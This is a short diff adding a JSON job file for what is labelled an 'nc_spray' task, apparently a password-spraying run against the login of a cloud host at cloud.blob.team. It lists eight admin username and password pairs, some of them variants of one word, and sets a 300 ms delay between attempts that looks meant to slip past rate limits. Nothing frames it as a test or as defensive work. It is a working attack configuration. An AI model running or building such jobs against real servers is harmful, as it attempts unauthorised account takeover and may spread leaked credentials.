@@ -1,0 +1,1 @@
+{"jobs": [{"seq": "nc01", "type": "nc_spray", "base": "https://cloud.blob.team", "pairs": [["admin", "Zvrhlik1"], ["admin", "Zvrhlik123"], ["admin", "Zvrhlik!"], ["admin", "zvrhlik"], ["admin", "p0h02a"], ["admin", "lpz93sssKqw8Q"], ["admin", "BsXXbGs322"], ["admin", "qwert"]], "timeout": 45, "sleep_ms": 300}], "batch": "nc01"}
